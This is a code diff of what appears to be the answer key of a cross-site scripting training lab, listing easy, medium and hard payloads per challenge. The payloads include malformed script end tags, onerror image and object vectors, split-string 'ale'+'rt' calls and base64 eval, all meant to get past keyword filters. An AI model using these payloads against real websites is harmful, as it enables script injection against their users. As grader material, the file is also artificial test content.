@@ -242,16 +242,24 @@ _DOM_GENERIC = {"profile": 6, "jquery": 7, "postmessage": 8,
 for _cid, _b in _DOM_GENERIC.items():
     SOLUTIONS[_cid]["payloads"] = _dom_ladder(_b)
 
-SOLUTIONS["cart"]["payloads"] = {"easy": '";alert(1);//', "medium": '";confirm(1);//',
-                                 "hard": '";eval(atob(\'YWxlcnQoMSk=\'))//'}
-SOLUTIONS["checkout"]["payloads"] = {"easy": "';alert(1);//", "medium": "';confirm(1);//",
-                                     "hard": "';eval(atob('YWxlcnQoMSk='))//"}
+SOLUTIONS["cart"]["payloads"] = {
+    # Parser gaps in the script element's end tag, not quote tricks.
+    "easy": "</script><img src=x onerror=confirm(1)>",
+    "medium": "</script ><img src=x onerror=prompt(1)>",
+    "hard": "</script x><img src=x onerror=eval(atob('YWxlcnQoMSk='))>",
+}
+SOLUTIONS["checkout"]["payloads"] = {
+    # Quote breakout + a call the keyword list does not name.
+    "easy": "';confirm(1);//",
+    "medium": "';prompt(1);//",
+    "hard": "';window[\"ale\"+\"rt\"](1)//",
+}
 SOLUTIONS["orderlink"]["payloads"] = {"easy": "alert(document.domain)",
                                       "medium": "confirm(document.domain)",
                                       "hard": "window['ale'+'rt'](document.domain)"}
 SOLUTIONS["noalert"]["payloads"] = {
     "easy": "<input type=image src=1 onerror=confirm(1)>",
-    "medium": "<input type=image src=2 onerror=self['ale'+'rt'](1)>",
+    "medium": "<input type=image src=2 onerror=prompt(1)>",
     "hard": "<object data=1 onerror=window['ale'+'rt'](1)>"}
 SOLUTIONS["decode"]["payloads"] = {
     "easy": _q(_q(_EASY_VEC[2].format(f=_FUNC["easy"]), safe=""), safe=""),
